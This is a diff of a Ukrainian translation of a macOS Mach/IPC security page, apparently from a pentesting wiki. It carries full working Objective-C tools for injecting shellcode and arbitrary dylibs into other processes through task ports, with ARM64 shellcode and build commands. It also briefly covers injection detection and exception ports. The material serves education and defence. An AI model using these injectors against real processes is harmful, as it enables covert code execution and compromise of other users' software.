-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to write remote thread memory: Error %s\n", mach_error_string(kr));
-return (-3);
-}
+    // Write the shellcode to the allocated memory
+    kr = mach_vm_write(remoteTask,                   // Task port
+	                   remoteCode64,                 // Virtual Address (Destination)
+	                   (vm_address_t) injectedCode,  // Source
+	                    0xa9);                       // Length of the source
 
 
-// Set the permissions on the allocated code memory
-kr  = vm_protect(remoteTask, remoteCode64, 0x70, FALSE, VM_PROT_READ | VM_PROT_EXECUTE);
+    if (kr != KERN_SUCCESS)
+    {
+	fprintf(stderr,"Unable to write remote thread memory: Error %s\n", mach_error_string(kr));
+	return (-3);
+    }
 
-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to set memory permissions for remote thread's code: Error %s\n", mach_error_string(kr));
-return (-4);
-}
 
-// Set the permissions on the allocated stack memory
-kr  = vm_protect(remoteTask, remoteStack64, STACK_SIZE, TRUE, VM_PROT_READ | VM_PROT_WRITE);
+    // Set the permissions on the allocated code memory
+    kr  = vm_protect(remoteTask, remoteCode64, 0x70, FALSE, VM_PROT_READ | VM_PROT_EXECUTE);
 
-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to set memory permissions for remote thread's stack: Error %s\n", mach_error_string(kr));
-return (-4);
-}
+    if (kr != KERN_SUCCESS)
+    {
+	fprintf(stderr,"Unable to set memory permissions for remote thread's code: Error %s\n", mach_error_string(kr));
+	return (-4);
+    }
 
-// Create thread to run shellcode
-struct arm_unified_thread_state remoteThreadState64;
-thread_act_t         remoteThread;
+    // Set the permissions on the allocated stack memory
+    kr  = vm_protect(remoteTask, remoteStack64, STACK_SIZE, TRUE, VM_PROT_READ | VM_PROT_WRITE);
 
-memset(&remoteThreadState64, '\0', sizeof(remoteThreadState64) );
+    if (kr != KERN_SUCCESS)
+    {
+	fprintf(stderr,"Unable to set memory permissions for remote thread's stack: Error %s\n", mach_error_string(kr));
+	return (-4);
+    }
 
-remoteStack64 += (STACK_SIZE / 2); // this is the real stack
-//remoteStack64 -= 8;  // need alignment of 16
+    // Create thread to run shellcode
+    struct arm_unified_thread_state remoteThreadState64;
+    thread_act_t         remoteThread;
 
-const char* p = (const char*) remoteCode64;
+    memset(&remoteThreadState64, '\0', sizeof(remoteThreadState64) );
 
-remoteThreadState64.ash.flavor = ARM_THREAD_STATE64;
-remoteThreadState64.ash.count = ARM_THREAD_STATE64_COUNT;
-remoteThreadState64.ts_64.__pc = (u_int64_t) remoteCode64;
-remoteThreadState64.ts_64.__sp = (u_int64_t) remoteStack64;
+    remoteStack64 += (STACK_SIZE / 2); // this is the real stack
+        //remoteStack64 -= 8;  // need alignment of 16
 
-printf ("Remote Stack 64  0x%llx, Remote code is %p\n", remoteStack64, p );
+    const char* p = (const char*) remoteCode64;
 
-kr = thread_create_running(remoteTask, ARM_THREAD_STATE64, // ARM_THREAD_STATE64,
-(thread_state_t) &remoteThreadState64.ts_64, ARM_THREAD_STATE64_COUNT , &remoteThread );
+    remoteThreadState64.ash.flavor = ARM_THREAD_STATE64;
+    remoteThreadState64.ash.count = ARM_THREAD_STATE64_COUNT;
+    remoteThreadState64.ts_64.__pc = (u_int64_t) remoteCode64;
+    remoteThreadState64.ts_64.__sp = (u_int64_t) remoteStack64;
 
-if (kr != KERN_SUCCESS) {
-fprintf(stderr,"Unable to create remote thread: error %s", mach_error_string (kr));
-return (-3);
-}
+    printf ("Remote Stack 64  0x%llx, Remote code is %p\n", remoteStack64, p );
 
-return (0);
+    kr = thread_create_running(remoteTask, ARM_THREAD_STATE64, // ARM_THREAD_STATE64,
+    (thread_state_t) &remoteThreadState64.ts_64, ARM_THREAD_STATE64_COUNT , &remoteThread );
+
+    if (kr != KERN_SUCCESS) {
+        fprintf(stderr,"Unable to create remote thread: error %s", mach_error_string (kr));
+        return (-3);
+    }
+
+    return (0);
 }
 
 pid_t pidForProcessName(NSString *processName) {
-NSArray *arguments = @[@"pgrep", processName];
-NSTask *task = [[NSTask alloc] init];
-[task setLaunchPath:@"/usr/bin/env"];
-[task setArguments:arguments];
+    NSArray *arguments = @[@"pgrep", processName];
+    NSTask *task = [[NSTask alloc] init];
+    [task setLaunchPath:@"/usr/bin/env"];
+    [task setArguments:arguments];
 
-NSPipe *pipe = [NSPipe pipe];
-[task setStandardOutput:pipe];
+    NSPipe *pipe = [NSPipe pipe];
+    [task setStandardOutput:pipe];
 
-NSFileHandle *file = [pipe fileHandleForReading];
+    NSFileHandle *file = [pipe fileHandleForReading];
 
-[task launch];
+    [task launch];
 
-NSData *data = [file readDataToEndOfFile];
-NSString *string = [[NSString alloc] initWithData:data encoding:NSUTF8StringEncoding];
+    NSData *data = [file readDataToEndOfFile];
+    NSString *string = [[NSString alloc] initWithData:data encoding:NSUTF8StringEncoding];
 
-return (pid_t)[string integerValue];
+    return (pid_t)[string integerValue];
 }
 
 BOOL isStringNumeric(NSString *str) {
-NSCharacterSet* nonNumbers = [[NSCharacterSet decimalDigitCharacterSet] invertedSet];
-NSRange r = [str rangeOfCharacterFromSet: nonNumbers];
-return r.location == NSNotFound;
+    NSCharacterSet* nonNumbers = [[NSCharacterSet decimalDigitCharacterSet] invertedSet];
+    NSRange r = [str rangeOfCharacterFromSet: nonNumbers];
+    return r.location == NSNotFound;
 }
 
 int main(int argc, const char * argv[]) {
-@autoreleasepool {
-if (argc < 2) {
-NSLog(@"Usage: %s <pid or process name>", argv[0]);
-return 1;
-}
+    @autoreleasepool {
+        if (argc < 2) {
+            NSLog(@"Usage: %s <pid or process name>", argv[0]);
+            return 1;
+        }
 
-NSString *arg = [NSString stringWithUTF8String:argv[1]];
-pid_t pid;
+        NSString *arg = [NSString stringWithUTF8String:argv[1]];
+        pid_t pid;
 
-if (isStringNumeric(arg)) {
-pid = [arg intValue];
-} else {
-pid = pidForProcessName(arg);
-if (pid == 0) {
-NSLog(@"Error: Process named '%@' not found.", arg);
-return 1;
-}
-else{
-printf("Found PID of process '%s': %d\n", [arg UTF8String], pid);
-}
-}
+        if (isStringNumeric(arg)) {
+            pid = [arg intValue];
+        } else {
+            pid = pidForProcessName(arg);
+            if (pid == 0) {
+                NSLog(@"Error: Process named '%@' not found.", arg);
+                return 1;
+            }
+            else{
+                printf("Found PID of process '%s': %d\n", [arg UTF8String], pid);
+            }
+        }
 
-inject(pid);
-}
+        inject(pid);
+    }
 
-return 0;
+    return 0;
 }
 ```
+
 </details>
+
 ```bash
 gcc -framework Foundation -framework Appkit sc_inject.m -o sc_inject
 ./inject <pi or string>
 ```
+
 > [!TIP]
-> Щоб це працювало на iOS, потрібен entitlement `dynamic-codesigning`, щоб мати можливість зробити доступну для запису пам'ять виконуваною.
+> Щоб це працювало в iOS, потрібен entitlement `dynamic-codesigning`, який дає змогу зробити пам’ять, доступну для запису, виконуваною.
 
-### Dylib Injection in thread via Task port
+### <span class="translation-source-anchor" id="dylib-injection-in-thread-via-task-port"></span>Ін’єкція dylib у потік через Task port
 
-У macOS **потоками** можна маніпулювати через **Mach** або за допомогою **posix `pthread` api**. Потік, який ми створили під час попередньої ін'єкції, було створено за допомогою Mach api, тому він **не є сумісним із posix**.
+У macOS **потоками** можна керувати через **Mach** або за допомогою **posix `pthread` API**. Потік, створений під час попередньої ін’єкції, було створено за допомогою Mach API, тому **він не сумісний із posix**.
 
-Було можливо **ін'єктувати простий shellcode** для виконання команди, оскільки йому **не потрібно було працювати із сумісними з posix** api, а лише з Mach. Для **складніших ін'єкцій** потрібно, щоб **потік** також був **сумісним із posix**.
+Можна було **ін’єктувати простий shellcode** для виконання команди, оскільки **йому не потрібно було працювати з API, сумісними з posix**, а лише з Mach. Для **складніших ін’єкцій** потрібно, щоб **потік** також був **сумісним із posix**.
 
-Тому, щоб **покращити потік**, він має викликати **`pthread_create_from_mach_thread`**, яка **створить коректний pthread**. Потім цей новий pthread зможе **викликати dlopen**, щоб **завантажити dylib** із системи. Таким чином, замість написання нового shellcode для виконання різних дій можна завантажувати власні бібліотеки.<sup>[[2]](#references)</sup>
+Тому, щоб **удосконалити потік**, він має викликати **`pthread_create_from_mach_thread`**, що **створить коректний pthread**. Потім цей новий pthread може **викликати dlopen**, щоб **завантажити dylib** із системи. Отже, замість написання нового shellcode для виконання різних дій можна завантажувати власні бібліотеки.<sup>[[2]](#references)</sup>
 
-Ви можете знайти **приклади dylib** тут (наприклад, той, що генерує log, який потім можна прослуховувати):
+Ви можете знайти **приклади dylib** (наприклад, бібліотеку, яка створює запис у журналі, за яким потім можна стежити):
 
 
 {{#ref}}
@@ -791,6 +823,7 @@ gcc -framework Foundation -framework Appkit sc_inject.m -o sc_inject
 <details>
 
 <summary>dylib_injector.m</summary>
+
 ```objectivec
 // gcc -framework Foundation -framework Appkit dylib_injector.m -o dylib_injector
 // Based on http://newosxbook.com/src.jl?tree=listings&file=inject.c
@@ -816,18 +849,18 @@ gcc -framework Foundation -framework Appkit sc_inject.m -o sc_inject
 // And I say, bullshit.
 kern_return_t mach_vm_allocate
 (
-vm_map_t target,
-mach_vm_address_t *address,
-mach_vm_size_t size,
-int flags
+        vm_map_t target,
+        mach_vm_address_t *address,
+        mach_vm_size_t size,
+        int flags
 );
 
 kern_return_t mach_vm_write
 (
-vm_map_t target_task,
-mach_vm_address_t address,
-vm_offset_t data,
-mach_msg_type_number_t dataCnt
+        vm_map_t target_task,
+        mach_vm_address_t address,
+        vm_offset_t data,
+        mach_msg_type_number_t dataCnt
 );
 
 
@@ -842,231 +875,234 @@ mach_msg_type_number_t dataCnt
 
 char injectedCode[] =
 
-// "\x00\x00\x20\xd4" // BRK X0     ; // useful if you need a break :)
+    // "\x00\x00\x20\xd4" // BRK X0     ; // useful if you need a break :)
 
-// Call pthread_set_self
+    // Call pthread_set_self
 
-"\xff\x83\x00\xd1" // SUB SP, SP, #0x20         ; Allocate 32 bytes of space on the stack for local variables
-"\xFD\x7B\x01\xA9" // STP X29, X30, [SP, #0x10] ; Save frame pointer and link register on the stack
-"\xFD\x43\x00\x91" // ADD X29, SP, #0x10        ; Set frame pointer to current stack pointer
-"\xff\x43\x00\xd1" // SUB SP, SP, #0x10         ; Space for the
-"\xE0\x03\x00\x91" // MOV X0, SP                ; (arg0)Store in the stack the thread struct
-"\x01\x00\x80\xd2" // MOVZ X1, 0                ; X1 (arg1) = 0;
-"\xA2\x00\x00\x10" // ADR X2, 0x14              ; (arg2)12bytes from here, Address where the new thread should start
-"\x03\x00\x80\xd2" // MOVZ X3, 0                ; X3 (arg3) = 0;
-"\x68\x01\x00\x58" // LDR X8, #44               ; load address of PTHRDCRT (pthread_create_from_mach_thread)
-"\x00\x01\x3f\xd6" // BLR X8                    ; call pthread_create_from_mach_thread
-"\x00\x00\x00\x14" // loop: b loop              ; loop forever
+    "\xff\x83\x00\xd1" // SUB SP, SP, #0x20         ; Allocate 32 bytes of space on the stack for local variables
+    "\xFD\x7B\x01\xA9" // STP X29, X30, [SP, #0x10] ; Save frame pointer and link register on the stack
+    "\xFD\x43\x00\x91" // ADD X29, SP, #0x10        ; Set frame pointer to current stack pointer
+    "\xff\x43\x00\xd1" // SUB SP, SP, #0x10         ; Space for the
+    "\xE0\x03\x00\x91" // MOV X0, SP                ; (arg0)Store in the stack the thread struct
+    "\x01\x00\x80\xd2" // MOVZ X1, 0                ; X1 (arg1) = 0;
+    "\xA2\x00\x00\x10" // ADR X2, 0x14              ; (arg2)12bytes from here, Address where the new thread should start
+    "\x03\x00\x80\xd2" // MOVZ X3, 0                ; X3 (arg3) = 0;
+    "\x68\x01\x00\x58" // LDR X8, #44               ; load address of PTHRDCRT (pthread_create_from_mach_thread)
+    "\x00\x01\x3f\xd6" // BLR X8                    ; call pthread_create_from_mach_thread
+    "\x00\x00\x00\x14" // loop: b loop              ; loop forever
 
-// Call dlopen with the path to the library
-"\xC0\x01\x00\x10"  // ADR X0, #56  ; X0 => "LIBLIBLIB...";
-"\x68\x01\x00\x58"  // LDR X8, #44 ; load DLOPEN
-"\x01\x00\x80\xd2"  // MOVZ X1, 0 ; X1 = 0;
-"\x29\x01\x00\x91"  // ADD   x9, x9, 0  - I left this as a nop
-"\x00\x01\x3f\xd6"  // BLR X8     ; do dlopen()
+    // Call dlopen with the path to the library
+    "\xC0\x01\x00\x10"  // ADR X0, #56  ; X0 => "LIBLIBLIB...";
+    "\x68\x01\x00\x58"  // LDR X8, #44 ; load DLOPEN
+    "\x01\x00\x80\xd2"  // MOVZ X1, 0 ; X1 = 0;
+    "\x29\x01\x00\x91"  // ADD   x9, x9, 0  - I left this as a nop
+    "\x00\x01\x3f\xd6"  // BLR X8     ; do dlopen()
 
-// Call pthread_exit
-"\xA8\x00\x00\x58"  // LDR X8, #20 ; load PTHREADEXT
-"\x00\x00\x80\xd2"  // MOVZ X0, 0 ; X1 = 0;
-"\x00\x01\x3f\xd6"  // BLR X8     ; do pthread_exit
+    // Call pthread_exit
+    "\xA8\x00\x00\x58"  // LDR X8, #20 ; load PTHREADEXT
+    "\x00\x00\x80\xd2"  // MOVZ X0, 0 ; X1 = 0;
+    "\x00\x01\x3f\xd6"  // BLR X8     ; do pthread_exit
 
-"PTHRDCRT"  // <-
-"PTHRDEXT"  // <-
-"DLOPEN__"  // <-
-"LIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIB"
-"\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
-"\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
-"\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
-"\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
-"\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" ;
+    "PTHRDCRT"  // <-
+    "PTHRDEXT"  // <-
+    "DLOPEN__"  // <-
+    "LIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIBLIB"
+    "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
+    "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
+    "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
+    "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00"
+    "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" "\x00" ;
 
 
 
 
 int inject(pid_t pid, const char *lib) {
 
-task_t remoteTask;
-struct stat buf;
+    task_t remoteTask;
+    struct stat buf;
 
-// Check if the library exists
-int rc = stat (lib, &buf);
+    // Check if the library exists
+    int rc = stat (lib, &buf);
 
-if (rc != 0)
-{
-fprintf (stderr, "Unable to open library file %s (%s) - Cannot inject\n", lib,strerror (errno));
-//return (-9);
-}
+    if (rc != 0)
+    {
+        fprintf (stderr, "Unable to open library file %s (%s) - Cannot inject\n", lib,strerror (errno));
+        //return (-9);
+    }
 
-// Get access to the task port of the process we want to inject into
-kern_return_t kr = task_for_pid(mach_task_self(), pid, &remoteTask);
-if (kr != KERN_SUCCESS) {
-fprintf (stderr, "Unable to call task_for_pid on pid %d: %d. Cannot continue!\n",pid, kr);
-return (-1);
-}
-else{
-printf("Gathered privileges over the task port of process: %d\n", pid);
-}
+    // Get access to the task port of the process we want to inject into
+    kern_return_t kr = task_for_pid(mach_task_self(), pid, &remoteTask);
+    if (kr != KERN_SUCCESS) {
+        fprintf (stderr, "Unable to call task_for_pid on pid %d: %d. Cannot continue!\n",pid, kr);
+        return (-1);
+    }
+    else{
+        printf("Gathered privileges over the task port of process: %d\n", pid);
+    }
 
-// Allocate memory for the stack
-mach_vm_address_t remoteStack64 = (vm_address_t) NULL;
-mach_vm_address_t remoteCode64 = (vm_address_t) NULL;
-kr = mach_vm_allocate(remoteTask, &remoteStack64, STACK_SIZE, VM_FLAGS_ANYWHERE);
+    // Allocate memory for the stack
+    mach_vm_address_t remoteStack64 = (vm_address_t) NULL;
+    mach_vm_address_t remoteCode64 = (vm_address_t) NULL;
+    kr = mach_vm_allocate(remoteTask, &remoteStack64, STACK_SIZE, VM_FLAGS_ANYWHERE);
 
-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to allocate memory for remote stack in thread: Error %s\n", mach_error_string(kr));
-return (-2);
-}
-else
-{
+    if (kr != KERN_SUCCESS)
+    {
+        fprintf(stderr,"Unable to allocate memory for remote stack in thread: Error %s\n", mach_error_string(kr));
+        return (-2);
+    }
+    else
+    {
 
-fprintf (stderr, "Allocated remote stack @0x%llx\n", remoteStack64);
-}
+        fprintf (stderr, "Allocated remote stack @0x%llx\n", remoteStack64);
+    }
 
-// Allocate memory for the code
-remoteCode64 = (vm_address_t) NULL;
-kr = mach_vm_allocate( remoteTask, &remoteCode64, CODE_SIZE, VM_FLAGS_ANYWHERE );
+    // Allocate memory for the code
+    remoteCode64 = (vm_address_t) NULL;
+    kr = mach_vm_allocate( remoteTask, &remoteCode64, CODE_SIZE, VM_FLAGS_ANYWHERE );
 
-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to allocate memory for remote code in thread: Error %s\n", mach_error_string(kr));
-return (-2);
-}
-
-
-// Patch shellcode
-
-int i = 0;
-char *possiblePatchLocation = (injectedCode );
-for (i = 0 ; i < 0x100; i++)
-{
-
-// Patching is crude, but works.
-//
-extern void *_pthread_set_self;
-possiblePatchLocation++;
+    if (kr != KERN_SUCCESS)
+    {
+        fprintf(stderr,"Unable to allocate memory for remote code in thread: Error %s\n", mach_error_string(kr));
+        return (-2);
+    }
 
 
-uint64_t addrOfPthreadCreate = dlsym ( RTLD_DEFAULT, "pthread_create_from_mach_thread"); //(uint64_t) pthread_create_from_mach_thread;
-uint64_t addrOfPthreadExit = dlsym (RTLD_DEFAULT, "pthread_exit"); //(uint64_t) pthread_exit;
-uint64_t addrOfDlopen = (uint64_t) dlopen;
+    // Patch shellcode
 
-if (memcmp (possiblePatchLocation, "PTHRDEXT", 8) == 0)
-{
-memcpy(possiblePatchLocation, &addrOfPthreadExit,8);
-printf ("Pthread exit  @%llx, %llx\n", addrOfPthreadExit, pthread_exit);
-}
+    int i = 0;
+    char *possiblePatchLocation = (injectedCode );
+    for (i = 0 ; i < 0x100; i++)
+    {
 
-if (memcmp (possiblePatchLocation, "PTHRDCRT", 8) == 0)
-{
-memcpy(possiblePatchLocation, &addrOfPthreadCreate,8);
-printf ("Pthread create from mach thread @%llx\n", addrOfPthreadCreate);
-}
-
-if (memcmp(possiblePatchLocation, "DLOPEN__", 6) == 0)
-{
-printf ("DLOpen @%llx\n", addrOfDlopen);
-memcpy(possiblePatchLocation, &addrOfDlopen, sizeof(uint64_t));
-}
-
-if (memcmp(possiblePatchLocation, "LIBLIBLIB", 9) == 0)
-{
-strcpy(possiblePatchLocation, lib );
-}
-}
-
-// Write the shellcode to the allocated memory
-kr = mach_vm_write(remoteTask,                   // Task port
-remoteCode64,                 // Virtual Address (Destination)
-(vm_address_t) injectedCode,  // Source
-0xa9);                       // Length of the source
+        // Patching is crude, but works.
+        //
+        extern void *_pthread_set_self;
+        possiblePatchLocation++;
 
 
-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to write remote thread memory: Error %s\n", mach_error_string(kr));
-return (-3);
-}
+        uint64_t addrOfPthreadCreate = dlsym ( RTLD_DEFAULT, "pthread_create_from_mach_thread"); //(uint64_t) pthread_create_from_mach_thread;
+        uint64_t addrOfPthreadExit = dlsym (RTLD_DEFAULT, "pthread_exit"); //(uint64_t) pthread_exit;
+        uint64_t addrOfDlopen = (uint64_t) dlopen;
+
+        if (memcmp (possiblePatchLocation, "PTHRDEXT", 8) == 0)
+        {
+            memcpy(possiblePatchLocation, &addrOfPthreadExit,8);
+            printf ("Pthread exit  @%llx, %llx\n", addrOfPthreadExit, pthread_exit);
+        }
+
+        if (memcmp (possiblePatchLocation, "PTHRDCRT", 8) == 0)
+        {
+            memcpy(possiblePatchLocation, &addrOfPthreadCreate,8);
+            printf ("Pthread create from mach thread @%llx\n", addrOfPthreadCreate);
+        }
+
+        if (memcmp(possiblePatchLocation, "DLOPEN__", 6) == 0)
+        {
+            printf ("DLOpen @%llx\n", addrOfDlopen);
+            memcpy(possiblePatchLocation, &addrOfDlopen, sizeof(uint64_t));
+        }
+
+        if (memcmp(possiblePatchLocation, "LIBLIBLIB", 9) == 0)
+        {
+            strcpy(possiblePatchLocation, lib );
+        }
+    }
+
+	// Write the shellcode to the allocated memory
+    kr = mach_vm_write(remoteTask,                   // Task port
+	                   remoteCode64,                 // Virtual Address (Destination)
+	                   (vm_address_t) injectedCode,  // Source
+	                    0xa9);                       // Length of the source
 
 
-// Set the permissions on the allocated code memory
-kr  = vm_protect(remoteTask, remoteCode64, 0x70, FALSE, VM_PROT_READ | VM_PROT_EXECUTE);
-
-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to set memory permissions for remote thread's code: Error %s\n", mach_error_string(kr));
-return (-4);
-}
-
-// Set the permissions on the allocated stack memory
-kr  = vm_protect(remoteTask, remoteStack64, STACK_SIZE, TRUE, VM_PROT_READ | VM_PROT_WRITE);
-
-if (kr != KERN_SUCCESS)
-{
-fprintf(stderr,"Unable to set memory permissions for remote thread's stack: Error %s\n", mach_error_string(kr));
-return (-4);
-}
+    if (kr != KERN_SUCCESS)
+    {
+        fprintf(stderr,"Unable to write remote thread memory: Error %s\n", mach_error_string(kr));
+        return (-3);
+    }
 
 
-// Create thread to run shellcode
-struct arm_unified_thread_state remoteThreadState64;
-thread_act_t         remoteThread;
+    // Set the permissions on the allocated code memory
+    kr  = vm_protect(remoteTask, remoteCode64, 0x70, FALSE, VM_PROT_READ | VM_PROT_EXECUTE);
 
-memset(&remoteThreadState64, '\0', sizeof(remoteThreadState64) );
+    if (kr != KERN_SUCCESS)
+    {
+        fprintf(stderr,"Unable to set memory permissions for remote thread's code: Error %s\n", mach_error_string(kr));
+        return (-4);
+    }
 
-remoteStack64 += (STACK_SIZE / 2); // this is the real stack
-//remoteStack64 -= 8;  // need alignment of 16
+    // Set the permissions on the allocated stack memory
+    kr  = vm_protect(remoteTask, remoteStack64, STACK_SIZE, TRUE, VM_PROT_READ | VM_PROT_WRITE);
 
-const char* p = (const char*) remoteCode64;
+    if (kr != KERN_SUCCESS)
+    {
+        fprintf(stderr,"Unable to set memory permissions for remote thread's stack: Error %s\n", mach_error_string(kr));
+        return (-4);
+    }
 
-remoteThreadState64.ash.flavor = ARM_THREAD_STATE64;
-remoteThreadState64.ash.count = ARM_THREAD_STATE64_COUNT;
-remoteThreadState64.ts_64.__pc = (u_int64_t) remoteCode64;
-remoteThreadState64.ts_64.__sp = (u_int64_t) remoteStack64;
 
-printf ("Remote Stack 64  0x%llx, Remote code is %p\n", remoteStack64, p );
+    // Create thread to run shellcode
+    struct arm_unified_thread_state remoteThreadState64;
+    thread_act_t         remoteThread;
 
-kr = thread_create_running(remoteTask, ARM_THREAD_STATE64, // ARM_THREAD_STATE64,
-(thread_state_t) &remoteThreadState64.ts_64, ARM_THREAD_STATE64_COUNT , &remoteThread );
+    memset(&remoteThreadState64, '\0', sizeof(remoteThreadState64) );
 
-if (kr != KERN_SUCCESS) {
-fprintf(stderr,"Unable to create remote thread: error %s", mach_error_string (kr));
-return (-3);
-}
+    remoteStack64 += (STACK_SIZE / 2); // this is the real stack
+        //remoteStack64 -= 8;  // need alignment of 16
 
-return (0);
+    const char* p = (const char*) remoteCode64;
+
+    remoteThreadState64.ash.flavor = ARM_THREAD_STATE64;
+    remoteThreadState64.ash.count = ARM_THREAD_STATE64_COUNT;
+    remoteThreadState64.ts_64.__pc = (u_int64_t) remoteCode64;
+    remoteThreadState64.ts_64.__sp = (u_int64_t) remoteStack64;
+
+    printf ("Remote Stack 64  0x%llx, Remote code is %p\n", remoteStack64, p );
+
+    kr = thread_create_running(remoteTask, ARM_THREAD_STATE64, // ARM_THREAD_STATE64,
+    (thread_state_t) &remoteThreadState64.ts_64, ARM_THREAD_STATE64_COUNT , &remoteThread );
+
+    if (kr != KERN_SUCCESS) {
+        fprintf(stderr,"Unable to create remote thread: error %s", mach_error_string (kr));
+        return (-3);
+    }
+
+    return (0);
 }
 
 
 
 int main(int argc, const char * argv[])
 {
-if (argc < 3)
-{
-fprintf (stderr, "Usage: %s _pid_ _action_\n", argv[0]);
-fprintf (stderr, "   _action_: path to a dylib on disk\n");
-exit(0);
-}
+    if (argc < 3)
+	{
+		fprintf (stderr, "Usage: %s _pid_ _action_\n", argv[0]);
+		fprintf (stderr, "   _action_: path to a dylib on disk\n");
+		exit(0);
+	}
 
-pid_t pid = atoi(argv[1]);
-const char *action = argv[2];
-struct stat buf;
+    pid_t pid = atoi(argv[1]);
+    const char *action = argv[2];
+    struct stat buf;
 
-int rc = stat (action, &buf);
-if (rc == 0) inject(pid,action);
-else
-{
-fprintf(stderr,"Dylib not found\n");
-}
+    int rc = stat (action, &buf);
+    if (rc == 0) inject(pid,action);
+    else
+    {
+        fprintf(stderr,"Dylib not found\n");
+    }
 
 }
 ```
+
 </details>
+
 ```bash
 gcc -framework Foundation -framework Appkit dylib_injector.m -o dylib_injector
 ./inject <pid-of-mysleep> </path/to/lib.dylib>
 ```
-### Перехоплення потоку через Task port <a href="#step-1-thread-hijacking" id="step-1-thread-hijacking"></a>
+
+### <span class="translation-source-anchor" id="перехоплення-потоку-через-task-port"></span><span class="translation-source-anchor" id="thread-hijacking-via-task-port"></span>Перехоплення потоку через порт task <a href="#step-1-thread-hijacking" id="step-1-thread-hijacking"></a>
 
 У цій техніці перехоплюється потік процесу:
 
@@ -1075,46 +1111,47 @@ gcc -framework Foundation -framework Appkit dylib_injector.m -o dylib_injector
 macos-thread-injection-via-task-port.md
 {{#endref}}
 
-### Виявлення ін'єкції через Task Port
+### <span class="translation-source-anchor" id="виявлення-інєкції-через-task-port"></span><span class="translation-source-anchor" id="task-port-injection-detection"></span>Виявлення ін’єкції через порт task
 
-Під час виклику `task_for_pid` або `thread_create_*` у структурі `task` з ядра збільшується лічильник, до якого можна отримати доступ із user mode, викликавши `task_info(task, TASK_EXTMOD_INFO, ...)`.
+Виклик `task_for_pid` або `thread_create_*` збільшує лічильник у структурі task ядра. До цього лічильника можна отримати доступ із режиму користувача, викликавши task_info(task, TASK_EXTMOD_INFO, ...)
 
-## Порти винятків
+## <span class="translation-source-anchor" id="exception-ports"></span>Порти винятків
 
-Коли у потоці виникає виняток, цей виняток надсилається на призначений порт винятків потоку. Якщо потік його не обробляє, він надсилається на порти винятків завдання. Якщо завдання його не обробляє, він надсилається на порт хоста, яким керує launchd (де він буде підтверджений). Це називається triage винятків.
+Коли в потоці виникає виняток, його надсилають до призначеного порту винятків потоку. Якщо потік його не обробляє, виняток надсилають до портів винятків task. Якщо task його не обробляє, виняток надсилають до порту host, яким керує launchd (де його буде підтверджено). Це називається поетапною обробкою винятків.
 
-Зазвичай зрештою, якщо звіт не було належним чином оброблено, він потрапляє до daemon ReportCrash. Однак інший потік у тому самому завданні також може обробити виняток — саме так працюють інструменти звітування про збої, як-от `PLCreashReporter`.
+Зверніть увагу: зазвичай, якщо виняток не оброблено належним чином, звіт зрештою обробить демон ReportCrash. Однак винятком може керувати інший потік у тому самому task — саме так працюють інструменти звітування про збої, як-от `PLCreashReporter`.
 
-## Інші об'єкти
+## <span class="translation-source-anchor" id="other-objects"></span>Інші об’єкти
 
-### Годинник
+### <span class="translation-source-anchor" id="clock"></span>Годинник
 
-Будь-який користувач може отримувати інформацію про годинник, однак для встановлення часу або зміни інших налаштувань потрібні права root.
+Будь-який користувач може отримати інформацію про годинник, але для встановлення часу чи зміни інших налаштувань потрібні права root.
 
-Щоб отримати інформацію, можна викликати функції з підсистеми `clock`, наприклад: `clock_get_time`, `clock_get_attributtes` або `clock_alarm`\
-Для зміни значень можна використати підсистему `clock_priv` із такими функціями, як `clock_set_time` і `clock_set_attributes`
+Щоб отримати інформацію, можна викликати функції підсистеми `clock`, як-от: `clock_get_time`, `clock_get_attributtes` або `clock_alarm`\
+Щоб змінити значення, можна скористатися підсистемою `clock_priv` із такими функціями, як `clock_set_time` і `clock_set_attributes`
 
-### Процесори та набір процесорів
+### <span class="translation-source-anchor" id="процесори-та-набір-процесорів"></span><span class="translation-source-anchor" id="processors-and-processor-set"></span>Процесори та набори процесорів
 
-API процесорів дають змогу керувати одним логічним процесором за допомогою таких функцій, як `processor_start`, `processor_exit`, `processor_info` і `processor_get_assignment`.
+API процесорів дають змогу керувати окремим логічним процесором за допомогою таких функцій, як `processor_start`, `processor_exit`, `processor_info` і `processor_get_assignment`.
 
-Крім того, API **набору процесорів** дають змогу об'єднати кілька процесорів у групу. Отримати набір процесорів за замовчуванням можна, викликавши **`processor_set_default`**.\
-Ось кілька цікавих API для взаємодії з набором процесорів:
+Крім того, API **наборів процесорів** дають змогу об’єднати кілька процесорів у групу. Набір процесорів за замовчуванням можна отримати, викликавши **`processor_set_default`**.\
+Ось кілька корисних API для роботи з набором процесорів:
 
 - `processor_set_statistics`
-- `processor_set_tasks`: Повертає масив send rights для всіх завдань у наборі процесорів
-- `processor_set_threads`: Повертає масив send rights для всіх потоків у наборі процесорів
